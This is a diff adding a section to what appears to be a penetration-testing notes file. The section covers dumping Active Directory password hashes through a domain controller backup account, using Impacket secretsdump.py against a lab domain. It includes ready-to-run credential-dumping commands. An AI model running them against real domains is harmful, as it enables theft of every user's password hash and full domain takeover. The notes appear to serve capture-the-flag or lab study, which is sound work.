@@ -1,3 +1,11 @@
+# Domain Controller backup account credentials
+### This account has unique permission that allows all Active Directory changes to be synced with this user account. This includes password hashes.
+Impacket "secretsdump.py". This will allow us to retrieve all of the password hashes that this user account (that is synced with the domain controller) has to offer. Exploiting this, we will effectively have full control over the AD Domain.
+```
+sudo python3 secretsdump.py spookysec.local/user@spookysec.local # spookysec.local is the domain here
+sudo python3 secretsdump.py user@spookysec.local # It also can be omitted
+```
+
 # With Metasploit
 
 * https://blog.razrsec.uk/steel-mountain-walkthrough/
